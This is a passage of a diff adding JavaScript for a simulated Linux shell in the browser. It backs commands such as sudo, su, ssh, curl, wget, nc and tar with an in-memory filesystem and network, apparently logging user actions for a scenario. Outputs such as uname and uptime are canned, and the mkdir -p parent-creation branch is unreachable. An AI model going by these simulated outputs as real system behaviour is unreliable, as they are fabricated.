+      var a = argv[i];
+      if (a === '-name' || a === '-iname') name = argv[++i];
+      else if (a === '-type') type = argv[++i];
+      else if (a === '-maxdepth') maxdepth = parseInt(argv[++i], 10);
+    }
+    var root = abs(ctx, start);
+    var node = V.get(ctx.fs, root);
+    if (!node) return bad('find: ' + start + ': No such file or directory');
+    var out = [];
+    V.walk(ctx.fs, root).forEach(function (it) {
+      if (it.depth > maxdepth) return;
+      if (type && it.node.t !== type) return;
+      if (name) {
+        var re = new RegExp('^' + name.replace(/[.+^${}()|[\]\\]/g, '\\$&').replace(/\*/g, '.*').replace(/\?/g, '.') + '$');
+        if (!re.test(V.basename(it.path))) return;
+      }
+      out.push(it.node.t === 'd' ? AC(it.path) : it.path);
+    });
+    return ok(out);
+  };
+
+  C.stat = function (ctx, argv) {
+    if (!argv.length) return bad('stat: missing operand');
+    var path = abs(ctx, argv[0]);
+    var node = V.get(ctx.fs, path);
+    if (!node) return bad('stat: cannot statx \'' + argv[0] + '\': No such file or directory');
+    var out = [
+      '  File: ' + AC(V.normalize(path)),
+      '  Size: ' + V.size(node) + '\tBlocks: 8\tIO Block: 4096\t' + (node.t === 'd' ? 'directory' : 'regular file'),
+      'Access: (' + node.mode.toString(8).padStart(4, '0') + '/' + V.modeString(node) + ')  Uid: (' + V.ownerName(node) + ')   Gid: (' + V.groupName(node) + ')',
+      'Modify: ' + new Date(node.mtime || Date.now()).toISOString()
+    ];
+    return ok(out);
+  };
+
+  C.file = function (ctx, argv) {
+    if (!argv.length) return bad('file: missing operand');
+    return ok(argv.map(function (f) {
+      var path = abs(ctx, f);
+      var node = V.get(ctx.fs, path);
+      if (!node) return f + ': cannot open (No such file or directory)';
+      if (node.t === 'd') return f + ': directory';
+      if (node.t === 'l') return f + ': symbolic link to ' + node.to;
+      var c = node.c || '';
+      if (node.isTar) return f + ': gzip compressed data, from Unix (tar archive)';
+      if (c.indexOf('\x00GZ') === 0) return f + ': gzip compressed data, from Unix';
+      if (/^[\x09\x0a\x0d\x20-\x7e]*$/.test(c)) return f + ': ASCII text';
+      return f + ': data';
+    }));
+  };
+
+  C.whoami = function (ctx) { return ok([ctx.user.name]); };
+  C.id = function (ctx) {
+    var gs = ctx.user.groups && ctx.user.groups.length ? ctx.user.groups : [ctx.user.name];
+    return ok(['uid=' + ctx.user.uid + '(' + ctx.user.name + ') gid=' + ctx.user.gid + '(' + ctx.user.name + ') groups=' +
+      ctx.user.gid + '(' + ctx.user.name + ')' + gs.map(function (g) { return ',' + g; }).join('')]);
+  };
+  C.groups = function (ctx) {
+    return ok([(ctx.user.groups && ctx.user.groups.length ? ctx.user.groups : [ctx.user.name]).join(' ')]);
+  };
+
+  C.echo = function (ctx, argv) {
+    return ok([argv.join(' ').replace(/\$([A-Z_]+)/g, function (m, k) { return ctx.env[k] !== undefined ? ctx.env[k] : ''; })]);
+  };
+  C.env = function (ctx) {
+    return ok(Object.keys(ctx.env).sort().map(function (k) { return k + '=' + ctx.env[k]; }));
+  };
+  C.export = function (ctx, argv) {
+    argv.forEach(function (a) {
+      var i = a.indexOf('=');
+      if (i > 0) ctx.env[a.slice(0, i)] = a.slice(i + 1);
+    });
+    return ok();
+  };
+  C.hostname = function (ctx) { return ok([ctx.host || 'relay']); };
+  C.uname = function (ctx, argv) {
+    if (argv.indexOf('-a') >= 0) return ok(['Linux ' + (ctx.host || 'relay') + ' 6.8.0-45-generic #45-Ubuntu SMP x86_64 GNU/Linux']);
+    return ok(['Linux']);
+  };
+  C.date = function () { return ok([new Date().toString().replace(/GMT.*/, 'UTC')]); };
+  C.uptime = function (ctx) {
+    return ok([' ' + new Date().toTimeString().slice(0, 5) + ' up 14 days,  3:11,  2 users,  load average: 0.08, 0.12, 0.09']);
+  };
+
+  CE.SHELL_TABLE = C;
+  S.C = C;
+  S.ok = ok;
+  S.bad = bad;
+  S.need = need;
+  S.readFile = readFile;
+  S.abs = abs;
+  S.parseFlags = parseFlags;
+  S.fmtDate = fmtDate;
+  S.lineCount = lineCount;
+})();
+
+(function () {
+  var CE = window.CE, V = CE.VFS, S = CE.Shell, C = S.C;
+  var ok = S.ok, bad = S.bad, need = S.need, abs = S.abs, DM = S.DM, AC = S.AC, HL = S.HL, BAD = S.BAD;
+
+  /* ---------------- file operations ---------------- */
+  C.mkdir = function (ctx, argv) {
+    var p = S.parseFlags(argv);
+    if (!p.a.length) return bad('mkdir: missing operand');
+    var errs = [];
+    p.a.forEach(function (a) {
+      var path = abs(ctx, a);
+      var parent = V.get(ctx.fs, V.dirname(path));
+      if (!parent || parent.t !== 'd') { errs.push('mkdir: cannot create directory \'' + a + '\': No such file or directory'); return; }
+      if (!V.can(parent, ctx.user, 'w')) { errs.push('mkdir: cannot create directory \'' + a + '\': Permission denied'); return; }
+      if (parent.kids[V.basename(path)]) { if (!p.f.p) errs.push('mkdir: cannot create directory \'' + a + '\': File exists'); return; }
+      if (p.f.p && !parent) {
+        // create parents
+        var cur = '';
+        V.normalize(path).split('/').filter(Boolean).forEach(function (seg) {
+          cur += '/' + seg;
+          if (!V.get(ctx.fs, cur)) V.mkdir(ctx.fs, cur, 493, ctx.user.name + ':' + ctx.user.name);
+        });
+        return;
+      }
+      V.mkdir(ctx.fs, path, 493, ctx.user.name + ':' + ctx.user.name);
+    });
+    return { out: [], err: errs, code: errs.length ? 1 : 0 };
+  };
+
+  C.touch = function (ctx, argv) {
+    if (!argv.length) return bad('touch: missing file operand');
+    argv.forEach(function (a) {
+      var path = abs(ctx, a);
+      var node = V.get(ctx.fs, path);
+      if (node) { node.mtime = Date.now(); return; }
+      var parent = V.get(ctx.fs, V.dirname(path));
+      if (!parent || !V.can(parent, ctx.user, 'w')) return;
+      parent.kids[V.basename(path)] = V.file('', 420, ctx.user.name + ':' + ctx.user.name);
+    });
+    return ok();
+  };
+
+  C.rm = function (ctx, argv) {
+    var p = S.parseFlags(argv);
+    if (!p.a.length) return bad('rm: missing operand');
+    var errs = [];
+    p.a.forEach(function (a) {
+      var path = abs(ctx, a);
+      var node = V.getRaw(ctx.fs, path);
+      if (!node) { if (!p.f.f) errs.push('rm: cannot remove \'' + a + '\': No such file or directory'); return; }
+      if (node.t === 'd' && !p.f.r && !p.f.R) { errs.push('rm: cannot remove \'' + a + '\': Is a directory'); return; }
+      if (node.lock) { errs.push('rm: cannot remove \'' + a + '\': Device or resource busy'); return; }
+      var parent = V.get(ctx.fs, V.dirname(path));
+      if (!V.can(parent, ctx.user, 'w')) { errs.push('rm: cannot remove \'' + a + '\': Permission denied'); return; }
+      if (node.t === 'd' && Object.keys(node.kids).length && !(p.f.r || p.f.R)) {
+        errs.push('rm: cannot remove \'' + a + '\': Directory not empty'); return;
+      }
+      V.remove(ctx.fs, path, true);
+    });
+    return { out: [], err: errs, code: errs.length ? 1 : 0 };
+  };
+
+  C.cp = function (ctx, argv) {
+    var p = S.parseFlags(argv);
+    if (p.a.length < 2) return bad('cp: missing destination file operand');
+    var dest = abs(ctx, p.a.pop());
+    var destNode = V.get(ctx.fs, dest);
+    var self = this;
+    var errs = [];
+    p.a.forEach(function (a) {
+      var src = abs(ctx, a);
+      var node = V.get(ctx.fs, src);
+      if (!node) { errs.push('cp: cannot stat \'' + a + '\': No such file or directory'); return; }
+      if (node.t === 'd' && !(p.f.r || p.f.R)) { errs.push('cp: -r not specified; omitting directory \'' + a + '\''); return; }
+      if (!V.can(node, ctx.user, 'r')) { errs.push('cp: cannot open \'' + a + '\' for reading: Permission denied'); return; }
+      var target = destNode && destNode.t === 'd' ? V.normalize(dest + '/' + V.basename(src)) : dest;
+      var parent = V.get(ctx.fs, V.dirname(target));
+      if (!parent || !V.can(parent, ctx.user, 'w')) { errs.push('cp: cannot create \'' + target + '\': Permission denied'); return; }
+      parent.kids[V.basename(target)] = JSON.parse(JSON.stringify(node));
+    });
+    return { out: [], err: errs, code: errs.length ? 1 : 0 };
+  };
+
+  C.mv = function (ctx, argv) {
+    var p = S.parseFlags(argv);
+    if (p.a.length < 2) return bad('mv: missing destination file operand');
+    var dest = abs(ctx, p.a.pop());
+    var destNode = V.get(ctx.fs, dest);
+    var errs = [];
+    p.a.forEach(function (a) {
+      var src = abs(ctx, a);
+      var node = V.getRaw(ctx.fs, src);
+      if (!node) { errs.push('mv: cannot stat \'' + a + '\': No such file or directory'); return; }
+      if (node.lock) { errs.push('mv: cannot move \'' + a + '\' to \'' + dest + '\': Device or resource busy'); return; }
+      var parent = V.get(ctx.fs, V.dirname(src));
+      if (!V.can(parent, ctx.user, 'w')) { errs.push('mv: cannot move \'' + a + '\': Permission denied'); return; }
+      var target = destNode && destNode.t === 'd' ? V.normalize(dest + '/' + V.basename(src)) : dest;
+      var tparent = V.get(ctx.fs, V.dirname(target));
+      if (!tparent || !V.can(tparent, ctx.user, 'w')) { errs.push('mv: cannot move \'' + a + '\': Permission denied'); return; }
+      delete parent.kids[V.basename(src)];
+      tparent.kids[V.basename(target)] = node;
+      if (ctx.cwd === src) ctx.cwd = target;
+    });
+    return { out: [], err: errs, code: errs.length ? 1 : 0 };
+  };
+
+  C.ln = function (ctx, argv) {
+    var p = S.parseFlags(argv);
+    if (p.a.length < 2) return bad('ln: missing file operand');
+    var src = abs(ctx, p.a[0]), dest = abs(ctx, p.a[1]);
+    var parent = V.get(ctx.fs, V.dirname(dest));
+    if (!parent || !V.can(parent, ctx.user, 'w')) return bad('ln: failed to create link: Permission denied');
+    if (p.f.s) {
+      parent.kids[V.basename(dest)] = V.link(p.a[0].charAt(0) === '/' ? p.a[0] : V.normalize(src), ctx.user.name + ':' + ctx.user.name);
+    } else {
+      var node = V.get(ctx.fs, src);
+      if (!node) return bad('ln: failed to access \'' + p.a[0] + '\': No such file or directory');
+      parent.kids[V.basename(dest)] = node;
+    }
+    return ok();
+  };
+
+  function parseMode(spec, cur) {
+    if (/^[0-7]{3,4}$/.test(spec)) return parseInt(spec, 8);
+    var m = cur, any = false;
+    spec.split(',').forEach(function (part) {
+      var re = /^([ugoa]*)([+\-=])([rwx]+)$/;
+      var x = re.exec(part);
+      if (!x) return;
+      any = true;
+      var who = x[1] || 'a';
+      var op = x[2];
+      var bits = 0;
+      if (x[3].indexOf('r') >= 0) bits |= 4;
+      if (x[3].indexOf('w') >= 0) bits |= 2;
+      if (x[3].indexOf('x') >= 0) bits |= 1;
+      var mask = 0, shift = 0;
+      if (who.indexOf('u') >= 0) { mask |= 0700; }
+      if (who.indexOf('g') >= 0) { mask |= 070; }
+      if (who.indexOf('o') >= 0) { mask |= 07; }
+      if (who.indexOf('a') >= 0) mask = 0777;
+      var full = (bits << 6) | (bits << 3) | bits;
+      if (op === '+') m = m | (full & mask);
+      else if (op === '-') m = m & ~(full & mask);
+      else m = (m & ~mask) | (full & mask);
+    });
+    return any ? m : null;
+  }
+
+  C.chmod = function (ctx, argv) {
+    var p = S.parseFlags(argv);
+    if (p.a.length < 2) return bad('chmod: missing operand');
+    var spec = p.a.shift();
+    var errs = [];
+    function apply(path) {
+      var node = V.getRaw(ctx.fs, path);
+      if (!node) { errs.push('chmod: cannot access \'' + path + '\': No such file or directory'); return; }
+      if (!V.can(node, ctx.user, 'w') && ctx.user.uid !== 0 && ctx.user.name !== V.ownerName(node)) {
+        errs.push('chmod: changing permissions of \'' + path + '\': Operation not permitted'); return;
+      }
+      var m = parseMode(spec, node.mode);
+      if (m === null) { errs.push('chmod: invalid mode: \'' + spec + '\''); return; }
+      node.mode = m;
+      ctx.flag('chmod', path, m);
+    }
+    p.a.forEach(function (a) {
+      var path = abs(ctx, a);
+      apply(path);
+      if (p.f.R || p.f.r) {
+        V.walk(ctx.fs, path).forEach(function (it) { if (it.path !== path) apply(it.path); });
+      }
+    });
+    return { out: [], err: errs, code: errs.length ? 1 : 0 };
+  };
+
+  function chownImpl(ctx, argv, kind) {
+    var p = S.parseFlags(argv);
+    if (p.a.length < 2) return bad(kind + ': missing operand');
+    var spec = p.a.shift();
+    var user = spec, group = null;
+    if (spec.indexOf(':') >= 0) { user = spec.split(':')[0]; group = spec.split(':')[1]; }
+    if (kind === 'chgrp') { group = spec; user = null; }
+    var errs = [];
+    function apply(path) {
+      var node = V.getRaw(ctx.fs, path);
+      if (!node) { errs.push(kind + ': cannot access \'' + path + '\': No such file or directory'); return; }
+      if (ctx.user.uid !== 0) { errs.push(kind + ': changing ownership of \'' + path + '\': Operation not permitted'); return; }
+      var cu = V.ownerName(node), cg = V.groupName(node);
+      node.owner = (user || cu) + ':' + (group || cg);
+      ctx.flag(kind, path, node.owner);
+    }
+    p.a.forEach(function (a) {
+      var path = abs(ctx, a);
+      apply(path);
+      if (p.f.R) V.walk(ctx.fs, path).forEach(function (it) { if (it.path !== path) apply(it.path); });
+    });
+    return { out: [], err: errs, code: errs.length ? 1 : 0 };
+  }
+  C.chown = function (ctx, argv) { return chownImpl(ctx, argv, 'chown'); };
+  C.chgrp = function (ctx, argv) { return chownImpl(ctx, argv, 'chgrp'); };
+
+  /* ---------------- text filters ---------------- */
+  C.wc = function (ctx, argv, stdin) {
+    var p = S.parseFlags(argv);
+    function count(text) {
+      var ls = S.lines(text);
+      var words = text.split(/\s+/).filter(Boolean).length;
+      return { l: ls.length, w: words, c: text.length };
+    }
+    function render(c, label) {
+      var parts = [];
+      if (p.f.l) parts.push(c.l); else if (p.f.w) parts.push(c.w); else if (p.f.c) parts.push(c.c);
+      else parts = [c.l, c.w, c.c];
+      return parts.join(' ') + (label ? ' ' + label : '');
+    }
+    if (p.a.length) {
+      var out = [], tot = { l: 0, w: 0, c: 0 };
+      p.a.forEach(function (f) {
+        var r = S.readFile(ctx, abs(ctx, f));
+        if (r.err) { out.push(BAD('wc: ' + f + ': ' + r.err)); return; }
+        var c = count(r.text || '');
+        tot.l += c.l; tot.w += c.w; tot.c += c.c;
+        out.push(render(c, f));
+      });
+      if (p.a.length > 1) out.push(render(tot, 'total'));
+      return ok(out);
+    }
+    return ok([render(count(stdin || ''), '')]);
+  };
+
+  C.sort = function (ctx, argv, stdin) {
+    var p = S.parseFlags(argv);
+    var text = stdin || '';
+    if (p.a.length) {
+      var r = S.readFile(ctx, S.abs(ctx, p.a[0]));
+      if (r.err) return bad('sort: ' + p.a[0] + ': ' + r.err);
+      ctx.markRead(S.abs(ctx, p.a[0]), r.text);
+      text = r.text || '';
+    }
+    var ls = S.lines(text);
+    if (p.f.n) ls.sort(function (a, b) { return parseFloat(a) - parseFloat(b); });
+    else ls.sort();
+    if (p.f.r) ls.reverse();
+    if (p.f.u) ls = ls.filter(function (l, i) { return i === 0 || l !== ls[i - 1]; });
+    return ok(ls);
+  };
+
+  C.uniq = function (ctx, argv, stdin) {
+    var p = S.parseFlags(argv);
+    var ls = S.lines(stdin || '');
+    var out = [], i = 0;
+    while (i < ls.length) {
+      var j = i;
+      while (j + 1 < ls.length && ls[j + 1] === ls[i]) j++;
+      var n = j - i + 1;
+      out.push((p.f.c ? String(n).padStart(7) + ' ' : '') + ls[i]);
+      i = j + 1;
+    }
+    return ok(out);
+  };
+
+  C.cut = function (ctx, argv, stdin) {
+    var p = S.parseFlags(argv, ['d', 'f']);
+    var d = p.f.d === undefined ? '\t' : p.f.d;
+    var fields = String(p.f.f || '1').split(',').map(function (n) { return parseInt(n, 10) - 1; });
+    var text = stdin || '';
+    if (p.a.length) {
+      var r = S.readFile(ctx, S.abs(ctx, p.a[0]));
+      if (r.err) return bad('cut: ' + p.a[0] + ': ' + r.err);
+      ctx.markRead(S.abs(ctx, p.a[0]), r.text);
+      text = r.text || '';
+    }
+    return ok(S.lines(text).map(function (l) {
+      var parts = l.split(d);
+      return fields.map(function (i) { return parts[i] === undefined ? '' : parts[i]; }).join(d);
+    }));
+  };
+
+  C.tr = function (ctx, argv, stdin) {
+    var p = S.parseFlags(argv);
+    var from = p.a[0] || '', to = p.a[1] || '';
+    var text = stdin || '';
+    if (p.f.d) return ok([S.lines(text).map(function (l) {
+      return l.split('').filter(function (ch) { return from.indexOf(ch) < 0; }).join('');
+    }).join('\n')]);
+    var out = text.split('').map(function (ch) {
+      var i = from.indexOf(ch);
+      return i >= 0 && to.charAt(i) ? to.charAt(i) : ch;
+    }).join('');
+    return ok(S.lines(out));
+  };
+
+  C.sed = function (ctx, argv, stdin) {
+    var p = S.parseFlags(argv, ['e']);
+    var script = p.a.shift();
+    if (!script) return bad('sed: no script specified');
+    var del = /^\/(.*)\/d$/.exec(script);
+    if (del) {
+      var dre;
+      try { dre = new RegExp(del[1]); } catch (e) { return bad('sed: bad regex'); }
+      var keep = function (text) { return text.split('\n').filter(function (l) { return !dre.test(l); }).join('\n'); };
+      if (p.f.i !== undefined) {
+        p.a.forEach(function (f) {
+          var n2 = V.get(ctx.fs, abs(ctx, f));
+          if (!n2) return;
+          if (!V.can(n2, ctx.user, 'w')) return;
+          n2.c = keep(n2.c);
+          ctx.markWrite(abs(ctx, f), n2.c);
+        });
+        return ok();
+      }
+      if (p.a.length) {
+        var rr = S.readFile(ctx, abs(ctx, p.a[0]));
+        if (rr.err) return bad('sed: can\'t read ' + p.a[0] + ': ' + rr.err);
+        ctx.markRead(abs(ctx, p.a[0]), rr.text);
+        return ok(S.lines(keep(rr.text || '')));
+      }
+      return ok(S.lines(keep(stdin || '')));
+    }
+    var m = /^s(.)(.*?)\1(.*?)\1([gi]*)$/.exec(script);
+    if (!m) return bad('sed: unsupported expression: ' + script);
+    var re;
+    try { re = new RegExp(m[2], m[4].indexOf('g') >= 0 ? 'g' : ''); } catch (e) { return bad('sed: bad regex'); }
+    var repl = m[3].replace(/\\(\d)/g, function (x, n) { return '$' + n; });
+    function sub(text) { return text.split('\n').map(function (l) { return l.replace(re, repl); }).join('\n'); }
+    if (p.f.i !== undefined) {
+      var out = [];
+      (p.a.length ? p.a : []).forEach(function (f) {
+        var path = abs(ctx, f);
+        var node = V.get(ctx.fs, path);
+        if (!node) { out.push(BAD('sed: can\'t read ' + f + ': No such file or directory')); return; }
+        if (!V.can(node, ctx.user, 'w')) { out.push(BAD('sed: couldn\'t open temporary file: Permission denied')); return; }
+        node.c = sub(node.c);
+        ctx.markWrite(path, node.c);
+      });
+      return { out: out, err: [], code: 0 };
+    }
+    if (p.a.length) {
+      var r = S.readFile(ctx, abs(ctx, p.a[0]));
+      if (r.err) return bad('sed: can\'t read ' + p.a[0] + ': ' + r.err);
+      ctx.markRead(abs(ctx, p.a[0]), r.text);
+      return ok(S.lines(sub(r.text || '')));
+    }
+    return ok(S.lines(sub(stdin || '')));
+  };
+
+  C.tee = function (ctx, argv, stdin) {
+    var p = S.parseFlags(argv);
+    p.a.forEach(function (f) {
+      var path = abs(ctx, f);
+      var node = V.get(ctx.fs, path);
+      if (node && !V.can(node, ctx.user, 'w')) return;
+      V.write(ctx.fs, path, (stdin || '') + '\n', p.f.a);
+      ctx.markWrite(path, stdin || '');
+    });
+    return ok(S.lines(stdin || ''));
+  };
+})();
+
+(function () {
+  var CE = window.CE, V = CE.VFS, S = CE.Shell, C = S.C;
+  var ok = S.ok, bad = S.bad, abs = S.abs, DM = S.DM, BAD = S.BAD;
+
+  function pad(s, n) { s = String(s); while (s.length < n) s = ' ' + s; return s; }
+
+  /* ---------------- processes ---------------- */
+  C.ps = function (ctx, argv) {
+    var a = argv.join(' ');
+    var all = a.indexOf('a') >= 0 || a.indexOf('e') >= 0 || a.indexOf('A') >= 0;
+    var procs = ctx.procs.filter(function (p) { return all || p.user === ctx.user.name; });
+    var out = [];
+    if (a.indexOf('u') >= 0) {
+      out.push(DM('USER       PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND'));
+      procs.forEach(function (p) {
+        out.push(p.user + ' '.repeat(Math.max(1, 9 - p.user.length)) + pad(p.pid, 6) +
+          pad((p.cpu || 0).toFixed(1), 5) + pad((p.mem || 0.1).toFixed(1), 5) +
+          pad(p.vsz || 12400, 7) + pad(p.rss || 3200, 6) + ' ?        Ss   09:12   0:0' + (p.pid % 9) + ' ' + p.cmd);
+      });
+    } else {
+      out.push(DM('    PID TTY          TIME CMD'));
+      procs.forEach(function (p) { out.push(pad(p.pid, 7) + ' ?        00:00:0' + (p.pid % 9) + ' ' + p.cmd); });
+    }
+    return ok(out);
+  };
+
+  C.kill = function (ctx, argv) {
+    var p = S.parseFlags(argv);
+    var force = !!p.f['9'];
+    p.a = p.a.filter(function (x) {
+      if (/^-\d+$/.test(x)) { if (parseInt(x.slice(1), 10) === 9) force = true; return false; }
+      return true;
+    });
+    if (!p.a.length) return bad('kill: usage: kill [-9] pid');
+    var out = [], errs = [];
+    p.a.forEach(function (x) {
+      var pid = parseInt(x, 10);
+      var proc = ctx.procs.filter(function (q) { return q.pid === pid; })[0];
+      if (!proc) { errs.push('bash: kill: (' + x + ') - No such process'); return; }
+      if (ctx.user.uid !== 0 && proc.user !== ctx.user.name) { errs.push('bash: kill: (' + x + ') - Operation not permitted'); return; }
+      ctx.killProc(proc.pid);
+      if (!force && proc.stubborn) out.push(DM('(' + pid + ') is still running - it ignores SIGTERM, try kill -9'));
+    });
+    return { out: out, err: errs, code: errs.length ? 1 : 0 };
+  };
+
+  C.pkill = function (ctx, argv) {
+    var p = S.parseFlags(argv, ['f']);
+    var pat = p.f.f || p.a[0];
+    if (!pat) return bad('pkill: no pattern given');
+    var re = S.regexFrom(pat, false);
+    var hits = ctx.procs.filter(function (x) { return re.test(x.cmd) && (ctx.user.uid === 0 || x.user === ctx.user.name); });
+    if (!hits.length) return { out: [], err: [], code: 1 };
+    hits.forEach(function (h) { ctx.killProc(h.pid); });
+    return ok();
+  };
+
+  /* ---------------- privilege ---------------- */
+  C.sudo = function (ctx, argv, stdin) {
+    if (!argv.length) return bad('usage: sudo command');
+    if (argv[0] === '-i' || argv[0] === 'su' || argv[0] === '-s') {
+      ctx.sessions = ctx.sessions || [];
+      ctx.sessions.push({ fs: ctx.fs, cwd: ctx.cwd, user: ctx.user, host: ctx.host, net: ctx.net });
+      ctx.user = ctx.users.root;
+      ctx.cwd = '/root';
+      return ok([DM('[sudo] password for ' + ctx.users.zero.name + ': ******'), DM('root session opened. exit returns.')]);
+    }
+    var name = argv[0];
+    var fn = C[name];
+    if (!fn) return bad('sudo: ' + name + ': command not found');
+    var old = ctx.user;
+    ctx.user = ctx.users.root;
+    try { return fn.call(C, ctx, argv.slice(1), stdin); } finally { ctx.user = old; }
+  };
+
+  C.su = function (ctx, argv) {
+    var who = argv[0] || 'root';
+    var user = ctx.users[who];
+    if (!user) return bad('su: user ' + who + ' does not exist');
+    function swap() {
+      ctx.sessions = ctx.sessions || [];
+      ctx.sessions.push({ fs: ctx.fs, cwd: ctx.cwd, user: ctx.user, host: ctx.host, net: ctx.net });
+      ctx.user = user;
+      ctx.cwd = user.home || '/' + who;
+      return ok([DM('Session switched to ' + who + '. exit returns.')]);
+    }
+    if (ctx.user.uid === 0) return swap();
+    if (!ctx.rootPass) return bad('su: Authentication failure');
+    return { out: [], err: [], code: 0, ask: { kind: 'password', label: 'Password: ', handler: function (c, v) {
+      return v === ctx.rootPass ? swap() : bad('su: Authentication failure');
+    } } };
+  };
+
+  /* ---------------- network ---------------- */
+  C.ssh = function (ctx, argv) {
+    var p = S.parseFlags(argv, ['i', 'p']);
+    var target = p.a[0];
+    if (!target) return bad('usage: ssh [-i identity_file] user@host');
+    var user = 'root', host = target;
+    if (target.indexOf('@') > 0) { user = target.split('@')[0]; host = target.split('@')[1]; }
+    var remote = ctx.net && ctx.net.hosts && ctx.net.hosts[host];
+    if (!remote) return bad('ssh: Could not resolve hostname ' + host + ': Name or service not known');
+    function connect() {
+      ctx.sessions = ctx.sessions || [];
+      ctx.sessions.push({ fs: ctx.fs, cwd: ctx.cwd, user: ctx.user, host: ctx.host, net: ctx.net });
+      if (!remote.fs) remote.fs = V.build(remote.spec || {});
+      var ru = (ctx.users && ctx.users[user]) || { name: user, uid: 1000, gid: 1000, groups: [user], home: '/home/' + user };
+      ctx.fs = remote.fs; ctx.cwd = remote.cwd || ('/home/' + user); ctx.user = ru;
+      ctx.host = host; ctx.net = remote.net || ctx.net;
+      ctx.flag('ssh', host, user);
+      return ok([DM('Warning: Permanently added \'' + host + '\' (ED25519) to the list of known hosts.'),
+        'Welcome to ' + host + ' - Ubuntu 24.04.1 LTS (GNU/Linux 6.8.0-45-generic x86_64)', '']);
+    }
+    if (p.f.i) {
+      var keyPath = abs(ctx, p.f.i);
+      var key = V.get(ctx.fs, keyPath);
+      if (!key) return bad('Warning: Identity file ' + p.f.i + ' not accessible: No such file or directory.');
+      if (!V.can(key, ctx.user, 'r')) return bad('Warning: Identity file ' + p.f.i + ' not accessible: Permission denied.');
+      if (key.mode & 63) return bad(['@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@',
+        '@         WARNING: UNPROTECTED PRIVATE KEY FILE!          @',
+        '@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@',
+        'Permissions 0' + key.mode.toString(8) + ' for \'' + p.f.i + '\' are too open.',
+        'It is required that your private key files are NOT accessible by others.',
+        'This private key will be ignored.',
+        'Load key "' + p.f.i + '": bad permissions']);
+      if (remote.key && key.c.indexOf(remote.key) < 0) return bad(user + '@' + host + ': Permission denied (publickey).');
+      return connect();
+    }
+    if (remote.pass) {
+      return { out: [], err: [], code: 0, ask: { kind: 'password', label: user + '@' + host + '\'s password: ', handler: function (c, v) {
+        return v === remote.pass ? connect() : bad(user + '@' + host + ': Permission denied (publickey,password).');
+      } } };
+    }
+    return connect();
+  };
+
+  C.curl = function (ctx, argv) {
+    var p = S.parseFlags(argv, ['X', 'd', 'o', 'H', 'A']);
+    var url = p.a[0];
+    if (!url) return bad('curl: no URL specified');
+    var net = ctx.net && ctx.net.endpoints;
+    var ep = net && (net[url] || net[url.replace(/\/$/, '')]);
+    if (!ep) return bad('curl: (6) Could not resolve host: ' + url.replace(/^https?:\/\//, '').split('/')[0]);
+    var res = typeof ep === 'function' ? ep(ctx, p) : ep;
+    if (p.f.o) {
+      var path = abs(ctx, p.f.o);
+      V.write(ctx.fs, path, res.body || '');
+      ctx.markWrite(path, res.body || '');
+      return ok([DM('  % Total    % Received  Time     Status'), DM('100 ' + (res.body || '').length + '    0:00:01  ' + (res.status || 200))]);
+    }
+    if ((res.status || 200) >= 400) return { out: [], err: ['curl: (22) The requested URL returned error: ' + res.status], code: 22 };
+    return ok(S.lines(res.body || ''));
+  };
+
+  C.wget = function (ctx, argv) {
+    var p = S.parseFlags(argv, ['O']);
+    var url = p.a[0];
+    if (!url) return bad('wget: missing URL');
+    var net = ctx.net && ctx.net.endpoints;
+    var ep = net && net[url];
+    if (!ep) return bad('wget: unable to resolve host address \'' + url.replace(/^https?:\/\//, '').split('/')[0] + '\'');
+    var res = typeof ep === 'function' ? ep(ctx, p) : ep;
+    var name = p.f.O || V.basename(url.split('?')[0]) || 'index.html';
+    var path = abs(ctx, name);
+    V.write(ctx.fs, path, res.body || '');
+    ctx.markWrite(path, res.body || '');
+    return ok([DM('--  ' + url), DM('Saving to: \'' + name + '\''),
+      DM('100%[' + '='.repeat(20) + '] ' + (res.body || '').length + '  --.-KB/s    in 0s'), '\'' + name + '\' saved']);
+  };
+
+  C.nc = function (ctx, argv) {
+    var host = argv[0], port = argv[1];
+    var banner = ctx.net && ctx.net.banners && ctx.net.banners[host + ':' + port];
+    if (!banner) return bad('nc: connect to ' + host + ' port ' + port + ' (tcp) failed: Connection refused');
+    return ok(S.lines(banner));
+  };
+})();
+
+(function () {
+  var CE = window.CE, V = CE.VFS, S = CE.Shell, C = S.C;
+  var ok = S.ok, bad = S.bad, abs = S.abs, DM = S.DM, AC = S.AC, BAD = S.BAD;
+
+  /* ---------------- archives and encoding ---------------- */
+  C.tar = function (ctx, argv) {
+    var p = S.parseFlags(argv, ['f', 'C']);
+    var f = p.f;
+    if (!f.f) return bad('tar: option requires an argument -- \'f\'');
+    var path = abs(ctx, f.f);
+    if (f.c) {
+      var entries = [];
+      p.a.forEach(function (a) {
+        var start = abs(ctx, a);
+        var node = V.get(ctx.fs, start);
+        if (!node) { return; }
+        if (!V.can(node, ctx.user, 'r')) return;
+        V.walk(ctx.fs, start).forEach(function (it) {
+          var rel = it.path === start ? V.basename(start) : V.basename(start) + it.path.slice(start.length);
+          entries.push({ p: rel, t: it.node.t, m: it.node.mode, o: it.node.owner, c: it.node.c || '' });
+        });
+      });
+      V.write(ctx.fs, path, '\x00TAR\n' + JSON.stringify(entries));
+      var t = V.get(ctx.fs, path);
+      if (t) t.isTar = true;
+      ctx.markWrite(path, 'tar');
+      ctx.flag('tar', path, entries.length);
+      return ok();
+    }
+    var node = V.get(ctx.fs, path);
+    if (!node) return bad('tar: ' + f.f + ': Cannot open: No such file or directory');
+    if (!V.can(node, ctx.user, 'r')) return bad('tar: ' + f.f + ': Cannot open: Permission denied');
+    if ((node.c || '').indexOf('\x00TAR') !== 0) return bad('tar: This does not look like a tar archive');
+    var list = JSON.parse(node.c.slice(5));
+    ctx.markRead(path, node.c);
+    if (f.t) return ok(list.map(function (e) { return e.p; }));
+    var base = f.C ? abs(ctx, f.C) : ctx.cwd;
+    list.forEach(function (e) {
+      var target = V.normalize(base + '/' + e.p);
+      if (e.t === 'd') { if (!V.get(ctx.fs, target)) V.mkdir(ctx.fs, target, e.m, ctx.user.name + ':' + ctx.user.name); }
+      else {
+        var parent = V.get(ctx.fs, V.dirname(target));
+        if (!parent || !V.can(parent, ctx.user, 'w')) return;
+        parent.kids[V.basename(target)] = V.file(e.c, e.m, e.o);
+      }
+    });
+    ctx.flag('untar', path, list.length);
+    return ok();
+  };
+
+  function b64enc(str) {
